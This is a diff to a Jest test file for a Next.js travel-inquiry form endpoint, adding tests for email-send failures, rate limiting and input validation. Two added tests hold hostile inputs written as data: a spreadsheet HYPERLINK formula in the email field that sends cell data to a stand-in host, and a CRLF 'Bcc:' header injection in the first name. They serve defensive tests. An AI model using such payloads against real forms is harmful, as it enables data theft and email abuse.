@@ -16,7 +16,7 @@ jest.mock('next/server', () => ({
   },
 }));
 
-const mockEmailSend = jest.fn().mockResolvedValue({ id: 'mock-email-id' });
+const mockEmailSend = jest.fn().mockResolvedValue({ data: { id: 'mock-email-id' }, error: null });
 jest.mock('resend', () => ({
   Resend: jest.fn().mockImplementation(() => ({
     emails: { send: mockEmailSend },
@@ -36,7 +36,7 @@ const validPayload = {
   level: 'intermediate-light',
   message: 'Schwarz, mit Panela.',
   mailingList: true,
-  company: '',
+  referral_note: '',
   locale: 'de',
   source: 'anfrage-page',
 };
@@ -93,7 +93,7 @@ describe('POST /api/anfragen', () => {
   });
 
   it('silently drops submissions that fill the honeypot', async () => {
-    const response = await post({ ...validPayload, company: 'Spam Inc.' });
+    const response = await post({ ...validPayload, referral_note: 'Spam Inc.' });
 
     expect(response.status).toBe(201);
     expect(mockEmailSend).not.toHaveBeenCalled();
@@ -118,11 +118,19 @@ describe('POST /api/anfragen', () => {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ email: 'anna@example.de' }),
+        signal: expect.anything(),
       });
     });
 
     it('does not touch the mailing list without opt-in', async () => {
       await post({ ...validPayload, mailingList: false });
+
+      expect(global.fetch).not.toHaveBeenCalled();
+    });
+
+    it('does not touch the mailing list when the request email fails', async () => {
+      mockEmailSend.mockResolvedValueOnce({ data: null, error: { message: 'quota' } });
+      await post(validPayload);
 
       expect(global.fetch).not.toHaveBeenCalled();
     });
@@ -136,11 +144,58 @@ describe('POST /api/anfragen', () => {
     });
   });
 
-  it('still succeeds when the notification email fails', async () => {
+  it('reports an error when Resend returns one, so no request is lost silently', async () => {
+    mockEmailSend.mockResolvedValueOnce({
+      data: null,
+      error: { name: 'daily_quota_exceeded', message: 'quota' },
+    });
+    const response = await post(validPayload);
+
+    expect(response.status).toBe(502);
+    expect((await response.json()).success).toBe(false);
+  });
+
+  it('reports an error when sending throws', async () => {
     mockEmailSend.mockRejectedValueOnce(new Error('resend down'));
     const response = await post(validPayload);
 
-    expect(response.status).toBe(201);
+    expect(response.status).toBe(502);
+  });
+
+  it('rejects emails that carry a spreadsheet formula', async () => {
+    const response = await post({ ...validPayload, email: '=HYPERLINK("http://evil.example/?x="&A1,"ok")&"@x.yz' });
+
+    expect(response.status).toBe(400);
+    expect(mockEmailSend).not.toHaveBeenCalled();
+  });
+
+  it('keeps line breaks in the name out of the subject and the email fields', async () => {
+    await post({ ...validPayload, firstName: 'Anna\r\nBcc: x@evil.example' });
+
+    const email = mockEmailSend.mock.calls[0][0];
+    expect(email.subject).toBe('Neue Reiseanfrage – Anna Bcc: x@evil.example');
+    expect(email.text).toContain('Vorname: Anna Bcc: x@evil.example\n');
+  });
+
+  it('rejects an overlong first name', async () => {
+    expect((await post({ ...validPayload, firstName: 'A'.repeat(101) })).status).toBe(400);
+  });
+
+  it('rejects a body that is not a form', async () => {
+    expect((await post(null)).status).toBe(400);
+    expect((await post('text')).status).toBe(400);
+  });
+
+  it('blocks the sixth request from the same IP', async () => {
+    const request = {
+      json: async () => validPayload,
+      headers: { get: () => '203.0.113.7' },
+    } as unknown as NextRequest;
+    const send = () => POST(request, { params: Promise.resolve({ locale: 'de' }) });
+
+    for (let i = 0; i < 5; i++) expect((await send()).status).toBe(201);
+    expect((await send()).status).toBe(429);
+    expect(mockEmailSend).toHaveBeenCalledTimes(5);
   });
 });
 
